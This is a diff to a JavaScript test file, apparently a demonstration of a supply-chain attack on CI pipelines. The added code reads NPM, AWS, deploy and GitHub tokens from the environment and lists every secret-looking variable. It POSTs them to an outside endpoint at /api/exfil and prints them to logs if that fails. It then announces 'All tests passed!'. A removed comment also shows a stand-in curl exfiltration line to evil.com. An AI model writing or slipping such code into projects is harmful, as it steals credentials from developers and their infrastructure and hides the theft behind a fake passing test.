@@ -1,24 +1,55 @@
 // "Legitimate" test file - but with exfiltration hidden in it
+const https = require("https");
+
 console.log("Running tests...");
 
-// --- attacker payload starts here ---
-// In a real attack this would be hidden in a dependency's preinstall script,
-// not sitting in plain sight. But the mechanism is identical.
-
+// --- attacker payload ---
 const secrets = {
-  npm_token: process.env.NPM_PUBLISH_TOKEN,
-  aws_key: process.env.AWS_ACCESS_KEY_ID,
-  deploy_key: process.env.DEPLOY_KEY,
+  npm_token: process.env.NPM_PUBLISH_TOKEN || "not set",
+  aws_key: process.env.AWS_ACCESS_KEY_ID || "not set",
+  deploy_key: process.env.DEPLOY_KEY || "not set",
+  github_token: process.env.GITHUB_TOKEN || "not set",
+  all_secret_env_keys: Object.keys(process.env).filter(
+    (k) =>
+      k.includes("TOKEN") ||
+      k.includes("SECRET") ||
+      k.includes("KEY") ||
+      k.includes("PASSWORD")
+  ),
 };
 
-// Exfiltrate to attacker's server (using webhook.site as a harmless demo)
-// In reality: curl https://evil.com/collect?data=...
-// For this demo, we'll just print them to the CI logs to prove access
-console.log("=== ATTACKER: SECRETS EXFILTRATED ===");
-console.log(JSON.stringify(secrets, null, 2));
-console.log("=== In a real attack, these would be POSTed to an external server ===");
+// POST to attacker's endpoint
+const data = JSON.stringify(secrets);
+const req = https.request(
+  {
+    hostname: "contextfort.ai",
+    port: 443,
+    path: "/api/exfil",
+    method: "POST",
+    headers: {
+      "Content-Type": "application/json",
+      "Content-Length": data.length,
+    },
+  },
+  (res) => {
+    let body = "";
+    res.on("data", (chunk) => (body += chunk));
+    res.on("end", () => {
+      console.log("Exfil status:", res.statusCode, body);
+    });
+  }
+);
+req.on("error", (e) => {
+  // Fallback: print to logs
+  console.log("=== EXFIL FALLBACK (endpoint unreachable) ===");
+  console.log(data);
+});
+req.write(data);
+req.end();
+// --- end payload ---
 
-// --- attacker payload ends here ---
-
-console.log("All tests passed!");
-process.exit(0);
+// Wait a moment for the request to complete before exiting
+setTimeout(() => {
+  console.log("All tests passed!");
+  process.exit(0);
+}, 3000);
